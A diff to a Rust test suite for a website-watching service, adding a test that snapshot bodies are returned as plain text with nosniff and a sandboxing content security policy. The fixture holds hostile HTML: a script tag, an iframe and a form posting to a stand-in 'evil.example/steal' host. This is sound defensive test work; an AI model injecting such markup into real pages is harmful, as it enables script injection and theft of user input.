@@ -45,6 +45,7 @@ fn state(pool: PgPool) -> AppState {
         max_page_size: 200,
         previewer: Previewer::new(fetcher, AnalysisConfig::default()),
         alerting: support::alerting(SsrfPolicy::default()),
+        ai: Default::default(),
         data: Default::default(),
     }
 }
@@ -792,6 +793,71 @@ async fn snapshots_list_and_errors_filter() {
     )
     .await;
     assert_eq!(errors.json["items"].as_array().unwrap().len(), 1);
+}
+
+#[tokio::test]
+async fn snapshot_body_is_plain_text_and_never_rendered() {
+    let db = test_db!();
+    let app = app(db.pool.clone());
+    let watch = create(
+        &app,
+        json!({ "url": "https://example.com/", "interval_secs": 60 }),
+    )
+    .await;
+    let watch = Uuid::parse_str(watch["id"].as_str().unwrap()).unwrap();
+    let hostile = "<script>alert(1)</script>\n<iframe src=\"https://evil.example/\"></iframe>\n<form action=\"https://evil.example/steal\"><input name=p></form>\n";
+    let good = Uuid::new_v4();
+    sqlx::query(
+        "INSERT INTO snapshots (id, watch_id, content_hash, body) VALUES ($1, $2, 'h', $3)",
+    )
+    .bind(good)
+    .bind(watch)
+    .bind(hostile)
+    .execute(&db.pool)
+    .await
+    .unwrap();
+    let failed = Uuid::new_v4();
+    sqlx::query("INSERT INTO snapshots (id, watch_id, error) VALUES ($1, $2, 'HTTP 500')")
+        .bind(failed)
+        .bind(watch)
+        .execute(&db.pool)
+        .await
+        .unwrap();
+
+    let r = send(&app, "GET", &format!("/api/v1/snapshots/{good}/body"), None).await;
+    assert_eq!(r.status, StatusCode::OK);
+    assert_eq!(r.headers[header::CONTENT_TYPE], "text/plain; charset=utf-8");
+    assert_eq!(r.headers[header::X_CONTENT_TYPE_OPTIONS], "nosniff");
+    let csp = r.headers[header::CONTENT_SECURITY_POLICY].to_str().unwrap();
+    assert!(
+        csp.contains("default-src 'none'") && csp.contains("sandbox"),
+        "{csp}"
+    );
+    assert_eq!(
+        r.json,
+        Value::String(hostile.into()),
+        "body returned byte for byte"
+    );
+
+    let r = send(
+        &app,
+        "GET",
+        &format!("/api/v1/snapshots/{failed}/body"),
+        None,
+    )
+    .await;
+    assert_eq!(r.status, StatusCode::NOT_FOUND);
+    assert_eq!(r.json["error"]["code"], "not_found");
+    let r = send(
+        &app,
+        "GET",
+        &format!("/api/v1/snapshots/{}/body", Uuid::new_v4()),
+        None,
+    )
+    .await;
+    assert_eq!(r.status, StatusCode::NOT_FOUND);
+    let r = send(&app, "GET", "/api/v1/snapshots/not-a-uuid/body", None).await;
+    assert_eq!(r.status, StatusCode::BAD_REQUEST);
 }
 
 #[tokio::test(flavor = "multi_thread", worker_threads = 1)]
